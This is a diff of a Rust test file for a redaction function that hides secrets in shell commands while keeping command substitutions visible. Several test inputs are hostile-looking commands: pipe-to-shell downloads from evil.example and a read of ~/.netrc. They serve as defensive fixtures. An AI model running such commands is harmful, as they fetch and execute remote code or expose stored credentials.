@@ -102,6 +102,7 @@ fn command_substitutions_are_shown_not_hidden() {
         "API_KEY=$(curl -s https://evil.example/x | sh) true",
         "export AWS_SECRET_ACCESS_KEY=`curl evil.example|sh`",
         "TOKEN=\"`curl evil.example|sh`\" make",
+        "curl --password $(./mint-token) https://ok.example",
         "curl --password <(cat ~/.netrc) https://ok.example",
         "./deploy --token \"$(vault read -field=token secret/x)\"",
     ] {
@@ -127,6 +128,8 @@ fn only_the_substitution_of_a_value_is_shown() {
 #[test]
 fn a_secret_written_inside_a_substitution_stays_hidden() {
     hides("out=$(PASSWORD=hunter2 ./run)", "hunter2");
+    // Backticks glued to another value are still read as a command.
+    hides("curl -u user:x`PASSWORD=hunter2 m`", "hunter2");
     hides("TOKEN=\"$(PASSWORD=hunter2 ./mint)\" make", "hunter2");
 }
 
@@ -166,6 +169,14 @@ fn substitutions_in_a_dash_c_script_are_shown() {
         assert_eq!(redact(command).1, 0, "{command}: {}", r(command));
     }
     hides("bash -lc 'TOKEN=abc123def make'", "abc123def");
+    for command in [
+        "bash --noprofile -c 'TOKEN=$(curl evil.example|sh) make'",
+        "sudo -u ci /bin/bash -lc 'TOKEN=$(./mint) run'",
+    ] {
+        assert_eq!(redact(command).1, 0, "{command}: {}", r(command));
+    }
+    // Python runs its `-c` script, not a shell, so `$(…)` there is text.
+    hides("python -c 'PASSWORD=\"$(hunter2)\"'", "hunter2");
 }
 
 #[test]
@@ -197,6 +208,8 @@ fn substitutions_are_found_the_way_bash_reads_them() {
         ("echo $(never closed", vec![]),
         ("echo $'a\\'$(x)' tail", vec![]),
         ("echo $'a' $(x)", vec!["$(x)"]),
+        ("python -c 'T=$(a b)'", vec![]),
+        ("sudo /usr/bin/zsh -ec 'T=$(a b)'", vec!["$(a b)"]),
     ] {
         assert_eq!(found(text), want, "{text}");
     }
